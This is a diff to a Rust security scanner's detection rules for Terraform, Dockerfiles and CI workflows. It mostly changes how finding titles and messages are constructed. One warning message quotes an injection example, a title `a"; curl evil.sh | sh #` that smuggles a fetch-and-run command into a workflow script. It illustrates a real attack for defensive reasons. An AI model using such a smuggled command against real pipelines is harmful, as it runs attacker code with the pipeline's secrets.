@@ -16,6 +16,7 @@ use regex::Regex;
 
 use crate::model::{fingerprint, Confidence, Finding, Kind, Severity};
 use crate::rules;
+use crate::{ours, said::said};
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum FileKind {
@@ -247,7 +248,7 @@ pub fn check(kind: FileKind, text: &str) -> Vec<Hit> {
             if !c.rule.kinds.contains(&kind) || !c.re.is_match(l) || c.unless.as_ref().is_some_and(|u| u.is_match(l)) {
                 continue;
             }
-            out.push(Hit { rule: c.rule.id, line: i as u32 + 1, severity: c.rule.severity, confidence: c.rule.confidence, title: c.rule.title.into(), message: c.rule.message.into() });
+            out.push(Hit { rule: c.rule.id, line: i as u32 + 1, severity: c.rule.severity, confidence: c.rule.confidence, title: said(c.rule.title), message: said(c.rule.message) });
         }
     }
     match kind {
@@ -313,8 +314,8 @@ fn terraform_blocks(lines: &[&str], out: &mut Vec<Hit>) {
             line: i as u32 + 1,
             severity: Some(if admin { Severity::High } else { Severity::Medium }),
             confidence: Confidence::Reachable,
-            title: if admin { "Admin or database port open to the whole internet".into() } else { "Ingress open to the whole internet".into() },
-            message: "This rule allows inbound traffic from any address (0.0.0.0/0). Limit it to the addresses that need it.".into(),
+            title: if admin { said("Admin or database port open to the whole internet") } else { said("Ingress open to the whole internet") },
+            message: said("This rule allows inbound traffic from any address (0.0.0.0/0). Limit it to the addresses that need it."),
         });
     }
 }
@@ -336,8 +337,8 @@ fn dockerfile_base_images(lines: &[&str], out: &mut Vec<Hit>) {
         let tag = last.split_once(':').map(|(_, t)| t);
         if tag.is_none() || tag == Some("latest") {
             out.push(Hit { rule: "unpinned-base-image", line: i as u32 + 1, severity: None, confidence: Confidence::Reachable,
-                title: format!("Base image not pinned: {}", &c[1]),
-                message: "The base image has no tag (or :latest), so every build can pull a different image. Pin a version tag, ideally with its @sha256 digest.".into() });
+                title: ours!("Base image not pinned: {}", &c[1]),
+                message: said("The base image has no tag (or :latest), so every build can pull a different image. Pin a version tag, ideally with its @sha256 digest.") });
         }
     }
 }
@@ -359,9 +360,9 @@ fn dockerfile_user(lines: &[&str], out: &mut Vec<Hit>) {
     }
     match last_user {
         None => out.push(Hit { rule: "container-runs-as-root", line: last_from as u32 + 1, severity: Some(Severity::Medium), confidence: Confidence::Reachable,
-            title: "Container runs as root (no USER)".into(), message: "The final stage never sets USER, so the app runs as root inside the container.".into() }),
+            title: said("Container runs as root (no USER)"), message: said("The final stage never sets USER, so the app runs as root inside the container.") }),
         Some((i, u)) if matches!(u.as_str(), "root" | "0" | "0:0" | "root:root") => out.push(Hit { rule: "container-runs-as-root", line: i as u32 + 1, severity: Some(Severity::Medium), confidence: Confidence::Reachable,
-            title: "Container runs as root".into(), message: "The final USER is root, so the app runs as root inside the container.".into() }),
+            title: said("Container runs as root"), message: said("The final USER is root, so the app runs as root inside the container.") }),
         _ => {}
     }
 }
@@ -403,8 +404,8 @@ fn workflow(lines: &[&str], out: &mut Vec<Hit>) {
         }
         if in_block.is_some() && untrusted.is_match(l) {
             out.push(Hit { rule: "ci-script-injection", line: i as u32 + 1, severity: None, confidence: Confidence::Reachable,
-                title: "Workflow script built from text an outsider controls".into(),
-                message: "A ${{ github.event... }} value that anyone can set (an issue or PR title, a branch name, a comment) is pasted into a script. A title like `a\"; curl evil.sh | sh #` runs in your workflow with its secrets. Pass it through env: and quote the variable instead.".into() });
+                title: said("Workflow script built from text an outsider controls"),
+                message: said("A ${{ github.event... }} value that anyone can set (an issue or PR title, a branch name, a comment) is pasted into a script. A title like `a\"; curl evil.sh | sh #` runs in your workflow with its secrets. Pass it through env: and quote the variable instead.") });
         }
         if let Some(c) = uses.captures(l) {
             let u = &c[2];
@@ -412,14 +413,14 @@ fn workflow(lines: &[&str], out: &mut Vec<Hit>) {
             let first_party = u.starts_with("actions/") || u.starts_with("github/");
             if !local && !first_party && u.contains('@') && !sha.is_match(u) {
                 out.push(Hit { rule: "ci-unpinned-action", line: i as u32 + 1, severity: None, confidence: Confidence::Reachable,
-                    title: format!("Third-party action not pinned to a commit: {u}"),
-                    message: "The action is referenced by a tag or branch, which its owner (or anyone who takes over the repo) can move to new code that then runs with your secrets. Pin it to a full commit SHA.".into() });
+                    title: ours!("Third-party action not pinned to a commit: {}", u),
+                    message: said("The action is referenced by a tag or branch, which its owner (or anyone who takes over the repo) can move to new code that then runs with your secrets. Pin it to a full commit SHA.") });
             }
         }
         if prt && re(r"^\s*ref\s*:\s*\$\{\{\s*github\.(event\.pull_request\.head\.(sha|ref)|head_ref)\s*\}\}").is_match(l) {
             out.push(Hit { rule: "ci-untrusted-checkout", line: i as u32 + 1, severity: None, confidence: Confidence::Reachable,
-                title: "pull_request_target checks out the PR's code".into(),
-                message: "pull_request_target runs with write access and secrets; checking out the PR head lets any fork run its own code with them.".into() });
+                title: said("pull_request_target checks out the PR's code"),
+                message: said("pull_request_target runs with write access and secrets; checking out the PR head lets any fork run its own code with them.") });
         }
         let t = l.trim_start();
         if t == "env:" && indent <= 4 {
@@ -428,8 +429,8 @@ fn workflow(lines: &[&str], out: &mut Vec<Hit>) {
         }
         if env_indent.is_some() && env_secret.is_match(l) {
             out.push(Hit { rule: "ci-secret-in-env", line: i as u32 + 1, severity: None, confidence: Confidence::Reachable,
-                title: "Secret exposed to every step of the workflow or job".into(),
-                message: "A secret set in a workflow- or job-level env: is visible to every step, including third-party actions. Set it only on the step that needs it.".into() });
+                title: said("Secret exposed to every step of the workflow or job"),
+                message: said("A secret set in a workflow- or job-level env: is visible to every step, including third-party actions. Set it only on the step that needs it.") });
         }
     }
 }
@@ -445,7 +446,7 @@ pub fn scan(root: &Path, files: &[PathBuf], include_tests: bool) -> (Vec<Finding
                 return None;
             }
             let meta = std::fs::metadata(p).ok()?;
-            if meta.len() > 1_000_000 {
+            if meta.len() > crate::LONGEST_TEXT {
                 return None;
             }
             let text = std::fs::read_to_string(p).ok()?;
